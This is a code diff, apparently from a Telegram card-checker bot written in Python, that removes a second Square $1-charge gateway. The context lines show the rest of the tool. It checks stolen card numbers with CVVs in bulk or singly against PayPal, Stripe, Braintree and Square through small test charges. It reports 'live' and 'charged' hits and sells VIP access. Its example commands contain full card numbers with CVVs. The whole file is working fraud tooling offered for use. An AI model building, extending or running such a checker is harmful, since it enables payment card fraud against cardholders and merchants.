-❌ 𝐃𝐞𝐜𝐥𝐢𝐧𝐞𝐝: <code>{declined}</code>
-⚠️ 𝐄𝐫𝐫𝐨𝐫: <code>{errors}</code>
-- - - - - - - - - - - - - - - -
-💳 𝐂𝐚𝐫𝐝: <code>{card_full}</code>
-- - - - - - - - - - - - - - - -
-📊 𝐓𝐨𝐭𝐚𝐥: <code>{counter}/{total}</code>"""
-            try:
-                await bot.edit_message_text(premium_emoji(panel), chat_id, panel_msg.message_id, reply_markup=markup)
-            except Exception: pass
-            await asyncio.sleep(1)
-        await bot.send_message(chat_id, premium_emoji(f"🚀 {gateway_name} complete!\n📊 Total: {counter} | 🔥 {charge} | 💵 {live} | ❌ {declined} | ⚠️ {errors}"))
-    except Exception as e:
-        await bot.send_message(chat_id, premium_emoji(f"❌ Error: {e}"))
-
-async def process_square2_file(file_path, chat_id, gateway_name="Square 1$ 2", username="Unknown"):
-    global hit_counter
-    if not HAS_PLAYWRIGHT:
-        await bot.send_message(chat_id, premium_emoji("❌ Playwright not installed on the server."))
-        return
-    user_id = chat_id
-    stop_users[user_id] = False
-    try:
-        charge = live = declined = errors = 0
-        counter = 0
-        with open(file_path, 'r', encoding='utf-8', errors='ignore') as f:
-            lines = f.readlines()
-        valid_cards = []
-        for line in lines:
-            valid_cards.extend(extract_cards_from_text(line))
-        total = len(valid_cards)
-        if total == 0:
-            await bot.send_message(chat_id, premium_emoji("❌ No valid cards found."))
-            return
-        panel_msg = await bot.send_message(chat_id, premium_emoji("🧪 Square 1$ 2 Checking..."))
-        us = get_user_status(user_id)
-        for card_full in valid_cards:
-            if stop_users.get(user_id):
-                await bot.send_message(chat_id, premium_emoji("🛑 Stopped."))
-                return
-            counter += 1
-            t0 = time.time()
-            result = await check_square2_card(card_full)
-            taken = round(time.time() - t0, 2)
-            status = result.get("status", "ERROR")
-            msg = result.get("message", "")
-            if status == "CHARGE":
-                charge += 1
-                text = await format_square2_response(card_full, result, taken, username, us, "Mass")
-                m = await bot.send_message(chat_id, text)
-                try: await bot.pin_chat_message(chat_id, m.message_id, disable_notification=True)
-                except Exception: pass
-                hit_counter += 1
-                await send_hit(chat_id, hit_counter, username, "🔥 Charge $1", msg, gateway_name)
-            elif status == "LIVE":
-                live += 1
-                text = await format_square2_response(card_full, result, taken, username, us, "Mass")
-                await bot.send_message(chat_id, text)
-                hit_counter += 1
-                await send_hit(chat_id, hit_counter, username, "💵 Live (Insufficient)", msg, gateway_name)
-            elif status == "DECLINED": declined += 1
-            else: errors += 1
             markup = kb([[{"text": "🛑 STOP", "callback_data": f"stop_mass_{user_id}"}]])
             panel = f"""⚡ {gateway_name}
 ⏱ 𝐓𝐢𝐦𝐞: <code>{taken}s</code>
@@ -2475,7 +2031,8 @@ async def scr_command(message):
         except Exception: pass
     except Exception as e:
         await bot.edit_message_text(premium_emoji(f"❌ Error: {e}"), message.chat.id, msg.message_id)
-        # ==================== Menus & Panels ====================
+
+# ==================== Menus & Panels ====================
 def _main_menu_rows():
     return [
         [{"text": "Gateways Auth", "callback_data": "auth_panel", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]},
@@ -2568,7 +2125,7 @@ async def vip_cmds_cb(call):
         "🚧 Pricing not opened yet\n\n"
         "🤖 <b>FREE COMMANDS:</b>\n"
         "• /start\n• /pp [card]\n• /st [card]\n• /vbv [card]\n"
-        "• /sq [card]\n• /sq2 [card]\n• /clean\n• /split [parts]\n• /bin [prefix]\n• /fl\n"
+        "• /sq [card]\n• /clean\n• /split [parts]\n• /bin [prefix]\n• /fl\n"
         "• /scr [link] [amount] — up to 10k\n• /stop\n• /code [key]"
     )
     back = [[{"text": "Back", "callback_data": "back_start", "style": "danger"}]]
@@ -2584,7 +2141,6 @@ async def check_panel_cb(call):
         [{"text": "PayPal", "callback_data": "check_paypal", "style": "primary", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["PAYPAL"]}],
         [{"text": "Stripe", "callback_data": "check_stripe", "style": "primary", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["STRIPE"]}],
         [{"text": "Square 1$", "callback_data": "check_square", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]}],
-        [{"text": "Square 1$ 2", "callback_data": "check_square2", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]}],
         [{"text": "Back", "callback_data": "back_start", "style": "danger"}],
     ]
     try: await bot.edit_message_text(text, call.message.chat.id, call.message.message_id, reply_markup=kb(rows))
@@ -2609,13 +2165,6 @@ async def check_square_cb(call):
     try: await bot.answer_callback_query(call.id)
     except Exception: pass
     try: await bot.edit_message_text(premium_emoji("🧪 Send card:\n<code>/sq [card]</code>\n\nExample:\n<code>/sq 5405344138117744|05|2027|775</code>"), call.message.chat.id, call.message.message_id)
-    except Exception: pass
-
-@bot.callback_query_handler(func=lambda call: call.data == "check_square2")
-async def check_square2_cb(call):
-    try: await bot.answer_callback_query(call.id)
-    except Exception: pass
-    try: await bot.edit_message_text(premium_emoji("🧪 Send card:\n<code>/sq2 [card]</code>\n\nExample:\n<code>/sq2 4272990000864939|07|31|980</code>"), call.message.chat.id, call.message.message_id)
     except Exception: pass
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith("stop_mass_"))
@@ -2755,39 +2304,6 @@ async def sq_check(message):
         hit_counter += 1
         await send_hit(message.chat.id, hit_counter, un, "💵 Live (Insufficient)", result.get("message", ""), "Square 1$")
 
-@bot.message_handler(commands=['sq2'])
-async def sq2_check(message):
-    if banned_guard(message): return
-    global hit_counter
-    uid = message.from_user.id
-    ALL_USERS.add(uid)
-    if uid not in ADMINS and (uid not in VIP_USERS or VIP_USERS[uid] < time.time()):
-        now = time.time()
-        if now - last_check_time.get(uid, 0) < ANTI_SPAM_SECONDS:
-            await bot.reply_to(message, premium_emoji(f"⏳ Wait {ANTI_SPAM_SECONDS}s.")); return
-        last_check_time[uid] = now
-    if not HAS_PLAYWRIGHT:
-        await bot.reply_to(message, premium_emoji("❌ Playwright not installed on the server.")); return
-    args = message.text.split()[1:]
-    if not args:
-        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/sq2 [card]</code>")); return
-    card = " ".join(args)
-    msg = await bot.reply_to(message, premium_emoji("🧪 Checking Square 1$ 2...\n⏱ up to 3 minutes"))
-    t0 = time.time()
-    result = await check_square2_card(card)
-    taken = round(time.time() - t0, 2)
-    un = message.from_user.username or message.from_user.first_name or "Unknown"
-    us = get_user_status(uid)
-    text = await format_square2_response(card, result, taken, un, us, "Single")
-    try: await bot.edit_message_text(text, message.chat.id, msg.message_id)
-    except Exception: pass
-    if result.get("status") == "CHARGE":
-        hit_counter += 1
-        await send_hit(message.chat.id, hit_counter, un, "🔥 Charge $1", result.get("message", ""), "Square 1$ 2")
-    elif result.get("status") == "LIVE":
-        hit_counter += 1
-        await send_hit(message.chat.id, hit_counter, un, "💵 Live (Insufficient)", result.get("message", ""), "Square 1$ 2")
-
 @bot.message_handler(commands=['stop'])
 async def stop(message):
     if banned_guard(message): return
@@ -2827,7 +2343,6 @@ async def handle_file_panel(message):
             [{"text": "Stripe Check", "callback_data": "gateway_stripe", "style": "primary", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["STRIPE"]}],
             [{"text": "Braintree 3DS", "callback_data": "gateway_braintree", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]}],
             [{"text": "Square 1$", "callback_data": "gateway_square", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]}],
-            [{"text": "Square 1$ 2", "callback_data": "gateway_square2", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]}],
         ]
         await bot.reply_to(message, premium_emoji(f"📁 File Received!\n💳 Cards: {count}\n\nChoose gateway:"), reply_markup=kb(rows))
     except Exception as e:
@@ -2852,14 +2367,13 @@ async def gateway_callback(call):
     chat_id = pending_files[uid]["chat_id"]
     try: await bot.edit_message_text(premium_emoji(f"✅ {gtype.upper()} selected! Processing..."), call.message.chat.id, call.message.message_id)
     except Exception: pass
-    gm = {"paypal": "PayPal", "stripe": "Stripe", "braintree": "Braintree 3DS", "square": "Square 1$", "square2": "Square 1$ 2"}
+    gm = {"paypal": "PayPal", "stripe": "Stripe", "braintree": "Braintree 3DS", "square": "Square 1$"}
     gname = gm.get(gtype, "Unknown")
     try:
         if gtype == "paypal": await process_paypal_file(fp, chat_id, gname, un)
         elif gtype == "stripe": await process_stripe_file(fp, chat_id, gname, un)
         elif gtype == "braintree": await process_braintree_file(fp, chat_id, gname, un)
         elif gtype == "square": await process_square_file(fp, chat_id, gname, un)
-        elif gtype == "square2": await process_square2_file(fp, chat_id, gname, un)
     except Exception as e:
         try: await bot.send_message(chat_id, premium_emoji(f"❌ Processing error: {e}"))
         except Exception: pass
@@ -2903,24 +2417,6 @@ async def show_square_cmd(message):
     if not _is_admin(message): return
     url = _load_square_url()
     await bot.reply_to(message, premium_emoji(f"🧪 Current Square URL:\n<code>{url}</code>"))
-
-@bot.message_handler(commands=['set_square2'])
-async def set_square2_cmd(message):
-    if not _is_admin(message): return
-    parts = message.text.split(maxsplit=1)
-    if len(parts) < 2:
-        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/set_square2 [url]</code>")); return
-    url = parts[1].strip()
-    if not url.startswith("http"):
-        await bot.reply_to(message, premium_emoji("❌ Must be a URL.")); return
-    _save_square2_url(url)
-    await bot.reply_to(message, premium_emoji(f"✅ Square 2 URL saved:\n<code>{url}</code>"))
-
-@bot.message_handler(commands=['show_square2'])
-async def show_square2_cmd(message):
-    if not _is_admin(message): return
-    url = _load_square2_url()
-    await bot.reply_to(message, premium_emoji(f"🧪 Current Square 2 URL:\n<code>{url}</code>"))
 
 @bot.message_handler(commands=['ban_user'])
 async def ban_user(message):
